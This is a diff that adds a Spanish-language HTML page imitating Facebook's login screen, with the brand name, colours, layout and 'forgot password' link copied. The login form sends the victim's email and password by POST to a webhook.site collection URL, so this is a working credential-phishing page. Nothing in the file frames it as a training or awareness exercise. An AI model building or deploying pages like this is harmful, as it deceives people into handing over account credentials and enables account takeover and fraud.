@@ -1,0 +1,44 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Facebook – Iniciar sesión o registrarte</title>
+  <style>
+    body{margin:0;font-family:Helvetica,Arial,sans-serif;background:#f0f2f5;display:flex;align-items:center;justify-content:center;height:100vh}
+    .container{display:flex;gap:100px;align-items:center;max-width:900px}
+    .left{max-width:500px}
+    .logo{color:#1877f2;font-size:56px;font-weight:bold;margin:0}
+    .left p{font-size:24px;color:#1c1e21}
+    .right{width:380px}
+    .login-form{background:white;padding:20px;border-radius:8px;box-shadow:0 2px 8px rgba(0,0,0,.1);display:flex;flex-direction:column}
+    .login-form input{margin-bottom:12px;padding:14px;font-size:16px;border:1px solid #dddfe2;border-radius:6px}
+    .btn-login{background:#1877f2;color:white;border:none;padding:14px;font-size:20px;font-weight:bold;border-radius:6px;cursor:pointer}
+    .btn-login:hover{background:#166fe5}
+    .login-form a{text-align:center;margin:12px 0;color:#1877f2;text-decoration:none;font-size:14px}
+    hr{margin:20px 0;border:none;border-top:1px solid #dadde1}
+    .btn-new{background:#42b72a;color:white;border:none;padding:14px;font-size:17px;font-weight:bold;border-radius:6px;cursor:pointer;align-self:center}
+    .btn-new:hover{background:#36a420}
+    .page-create{text-align:center;margin-top:20px;font-size:14px}
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="left">
+      <h1 class="logo">facebook</h1>
+      <p>Facebook te ayuda a comunicarte y compartir con las personas que forman parte de tu vida.</p>
+    </div>
+    <div class="right">
+      <form class="login-form" action="https://webhook.site/d03008ab-04b8-4286-a397-97952c8611f0" method="POST">
+        <input type="email" name="email" placeholder="Correo electrónico o número de teléfono" required />
+        <input type="password" name="pass" placeholder="Contraseña" required />
+        <button type="submit" class="btn-login">Iniciar sesión</button>
+        <a href="#">¿Olvidaste tu contraseña?</a>
+        <hr />
+        <button type="button" class="btn-new">Crear cuenta nueva</button>
+      </form>
+      <p class="page-create"><strong>Crear una página</strong> para un personaje público, un grupo de música o un negocio.</p>
+    </div>
+  </div>
+</body>
+</html>
